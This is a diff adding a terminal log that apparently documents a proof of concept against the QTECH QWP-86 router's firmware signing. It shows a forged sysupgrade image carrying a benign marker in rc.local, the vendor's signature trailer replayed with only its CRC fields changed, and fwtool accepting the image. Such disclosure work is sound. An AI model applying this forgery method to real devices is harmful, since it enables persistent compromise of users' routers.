@@ -1,0 +1,31 @@
+$ tar -tvf poc-forged.bin
+drwxr-xr-x 0/0               0 2025-03-06 17:50 sysupgrade-qtech_qwp-86/
+-rw-r--r-- 0/0              19 2025-03-06 17:50 sysupgrade-qtech_qwp-86/CONTROL
+-rw-r--r-- 0/0         4021236 2025-03-06 17:50 sysupgrade-qtech_qwp-86/kernel
+-rw-r--r-- 0/0        12099584 2025-03-06 17:50 sysupgrade-qtech_qwp-86/root
+$ tar -xOf poc-forged.bin sysupgrade-qtech_qwp-86/root > root.poc.sqfs
+$ unsquashfs -s root.poc.sqfs | head -2
+Found a valid SQUASHFS 4:0 superblock on root.poc.sqfs.
+Creation or last append time Mon Dec 28 21:13:09 2026
+$ unsquashfs -cat root.poc.sqfs etc/rc.local
+# Put your custom commands here that should be executed once
+# the system init finished. By default this file does nothing.
+
+sleep 120; sh /usr/lib/lua/cpeagent/logwatcher.sh &
+exit 0
+
+# PoC marker: code added by the attacker-built image
+echo FORGED-IMAGE-BOOTED > /tmp/poc_backdrop
+$ unsquashfs -cat root.poc.sqfs www/poc-marker.txt
+B16-12 forged image marker
+$ sha256sum vendor.bin poc-forged.bin
+d5f85f27605ee7a8ae0ba14286ffd71be576ce7343977bc30f1c575c1fb6fe19  downloads/batch_16/qtech/qtech_qwp-86_v1.14.0-e.bin
+18b6dde3807cb308247d393181df4afcf4abe0065557e02b5477d3fa51298eed  cve_reports/QTECH/QWP-86__B16-12/_work/poc-forged.bin
+$ cmp <(tail -c 824 vendor.bin) <(tail -c 824 poc-forged.bin) && echo "trailer (metadata JSON + usign signature + ucert) replayed byte for byte"
+/proc/self/fd/13 /proc/self/fd/15 differ: byte 281, line 2
+$ qemu-aarch64 -L rootfs rootfs/usr/bin/fwtool -q -i forged.meta poc-forged.bin; echo exit=$?
+exit=0
+$ qemu-aarch64 -L rootfs rootfs/usr/bin/fwtool -q -s forged.ucert poc-forged.bin; cmp forged.ucert vendor.ucert && echo identical
+identical
+$ python: byte offsets (in the 824-byte trailer) that differ between vendor and forged image
+[280, 281, 282, 283, 812, 813, 814, 815] -> trailer header CRC32 fields at +0x118 and +0x32c (magic "FWx0" headers at +0x114, +0x328)
